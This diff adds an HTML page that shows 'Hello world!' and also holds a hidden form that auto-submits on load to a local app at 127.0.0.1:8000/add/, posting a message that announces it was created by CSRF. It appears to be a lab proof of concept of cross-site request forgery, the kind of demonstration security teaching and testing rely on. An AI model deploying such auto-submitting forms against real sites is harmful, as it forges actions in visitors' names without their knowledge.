@@ -1,0 +1,21 @@
+<html>
+
+ 
+
+<body>
+
+Hello world!
+
+<body onload="document.forms[0].submit()"></body>
+<form action="http://127.0.0.1:8000/add/" method="POST">
+  <input type="hidden" name="content" value="This post was created by CSRF!">
+  <input type="submit" value="Submit">
+</form>
+ 
+
+</body>
+
+ 
+
+</html>
+ 
